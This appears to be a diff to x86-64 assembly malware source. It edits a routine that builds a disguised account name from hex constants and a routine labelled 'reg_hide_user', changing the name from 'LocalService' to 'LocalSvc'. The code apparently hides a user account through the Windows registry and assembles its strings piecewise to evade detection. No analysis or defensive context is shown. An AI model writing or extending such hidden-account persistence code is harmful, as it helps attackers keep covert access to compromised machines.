@@ -99,11 +99,9 @@ load_advapi32:
 build_wide_strings:
     mov rax, 0x00610063006f004c
     mov [rbp - 256], rax
-    mov rax, 0x007200650053006c
+    mov rax, 0x006300760053006c
     mov [rbp - 248], rax
-    mov rax, 0x0065006300690076
-    mov [rbp - 240], rax
-    mov word ptr [rbp - 232], 0
+    mov word ptr [rbp - 240], 0
 
     mov rax, 0x0032006e00640048
     mov [rbp - 320], rax
@@ -265,11 +263,9 @@ reg_hide_user:
     test eax, eax
     jnz done
 
-    mov rax, 0x7265536c61636f4c
+    mov rax, 0x6376536c61636f4c
     mov [rbp - 512], rax
-    mov eax, 0x65636976
-    mov [rbp - 504], eax
-    mov byte ptr [rbp - 500], 0
+    mov byte ptr [rbp - 504], 0
 
     mov dword ptr [rbp - 64], 0
 
